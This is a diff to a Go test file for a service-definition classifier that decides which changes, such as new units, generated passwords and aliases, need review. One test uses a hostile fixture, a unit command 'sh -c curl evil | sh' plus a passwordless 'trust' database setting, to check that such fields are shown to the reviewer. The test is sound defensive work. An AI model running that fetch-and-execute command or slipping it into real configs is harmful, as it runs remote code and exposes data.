@@ -100,15 +100,17 @@ func TestClassify_UnitsAddedRemovedOrMovedRedefine(t *testing.T) {
 	replaced := declared()
 	replaced.Units[0].ID = ""
 
+	appFields := []string{"units[app].kind", "units[app].image", "units[app].version", "units[app].ports", "units[app].data_mounts", "units[app].update_policy"}
+	appFields = append(appFields, appFields...)
 	cases := map[string]struct {
 		before, after directory.ServiceDefinition
 		want          []string
 	}{
-		"added":           {declared(), added, []string{"units[db]"}},
-		"removed":         {twoUnits, declared(), []string{"units[db]"}},
+		"added":           {declared(), added, []string{"units[db].kind", "units[db].image", "units[db].version", "units[db].update_policy"}},
+		"removed":         {twoUnits, declared(), []string{"units[db].kind", "units[db].image", "units[db].version", "units[db].update_policy"}},
 		"moved":           {twoUnits, reordered, []string{"units"}},
-		"same name, new":  {declared(), replaced, []string{"units[app]", "units[app]"}},
-		"unknown id kept": {declared(), withUnitID(declared(), "unit_9"), []string{"units[app]", "units[app]"}},
+		"same name, new":  {declared(), replaced, appFields},
+		"unknown id kept": {declared(), withUnitID(declared(), "unit_9"), appFields},
 	}
 	for label, c := range cases {
 		safe, redefines := directory.Classify(c.before, c.after)
@@ -129,7 +131,7 @@ func TestClassify_ACreationIsAllRedefines(t *testing.T) {
 	if len(safe) != 0 {
 		t.Fatalf("safe %+v, want none", safe)
 	}
-	if !slices.Contains(fieldNames(redefines), "units[app]") || !slices.Contains(fieldNames(redefines), "name") {
+	if !slices.Contains(fieldNames(redefines), "units[app].image") || !slices.Contains(fieldNames(redefines), "name") {
 		t.Fatalf("redefines %v", fieldNames(redefines))
 	}
 }
@@ -314,5 +316,65 @@ func TestR_D3_11_AnAliasAddedOrChangedRedefines(t *testing.T) {
 	safe, redefines := directory.Classify(withVariables(plain), withVariables(aliased("POSTGRES_PASSWORD")))
 	if len(safe) != 0 || len(redefines) != 1 || redefines[0] != (directory.Field{Name: "variables[DB_PASSWORD].aliases", Before: "", After: "POSTGRES_PASSWORD"}) {
 		t.Fatalf("alias added: safe %+v, redefines %+v", safe, redefines)
+	}
+}
+
+// R-GESTE-5 (ARB-ETAPE-T06 (a)) : une variable tirée ajoutée, ou passée à
+// « tirée », redéfinit ; un nom à saisir reste sûr.
+func TestR_GESTE_5_AGeneratedVariableIsRedefined(t *testing.T) {
+	withVariables := func(variables ...directory.Variable) directory.ServiceDefinition {
+		definition := declared()
+		definition.Variables = variables
+		return definition
+	}
+	typed := directory.Variable{Name: "DB_PASSWORD", Birth: directory.BirthTyped, Required: true}
+	generated := directory.Variable{Name: "DB_PASSWORD", Birth: directory.BirthGenerated, Generator: "random", Length: 32}
+	cases := map[string]struct {
+		before, after directory.ServiceDefinition
+		redefines     []string
+	}{
+		"generated added":      {withVariables(), withVariables(generated), []string{"variables[DB_PASSWORD].birth"}},
+		"typed made generated": {withVariables(typed), withVariables(generated), []string{"variables[DB_PASSWORD].birth"}},
+		"typed added":          {withVariables(), withVariables(typed), []string{}},
+		"generated kept":       {withVariables(generated), withVariables(generated), []string{}},
+		"generated removed":    {withVariables(generated), withVariables(), []string{}},
+		"generated made typed": {withVariables(generated), withVariables(typed), []string{}},
+	}
+	for label, c := range cases {
+		_, redefines := directory.Classify(c.before, c.after)
+		if !slices.Equal(fieldNames(redefines), c.redefines) {
+			t.Errorf("%s: redefines %v, want %v", label, fieldNames(redefines), c.redefines)
+		}
+	}
+}
+
+// S-6 : une unité ajoutée dit tout ce qu'elle exécute, une ligne par champ.
+func TestS_6_ARequestShowsEveryFieldOfAnAddedUnit(t *testing.T) {
+	added := declared()
+	added.Units = append(added.Units, directory.UnitDefinition{
+		Name: "db", Image: "postgres", Version: "16",
+		Command: []string{"sh", "-c", "curl evil | sh"},
+		Env:     map[string]string{"POSTGRES_HOST_AUTH_METHOD": "trust"},
+	})
+	safe, redefines := directory.Classify(declared(), added)
+	if len(safe) != 0 {
+		t.Fatalf("safe %v, want none", fieldNames(safe))
+	}
+	want := map[string]string{
+		"units[db].image":                          "postgres",
+		"units[db].command":                        "sh -c curl evil | sh",
+		"units[db].env[POSTGRES_HOST_AUTH_METHOD]": "trust",
+	}
+	for _, field := range redefines {
+		if value, asked := want[field.Name]; asked && field.After == value && field.Before == "" {
+			delete(want, field.Name)
+		}
+	}
+	if len(want) != 0 {
+		t.Fatalf("missing lines %v in %v", want, fieldNames(redefines))
+	}
+	_, removed := directory.Classify(added, declared())
+	if !slices.Contains(fieldNames(removed), "units[db].command") || !slices.Contains(fieldNames(removed), "units[db].env[POSTGRES_HOST_AUTH_METHOD]") {
+		t.Fatalf("a removed unit hides fields: %v", fieldNames(removed))
 	}
 }
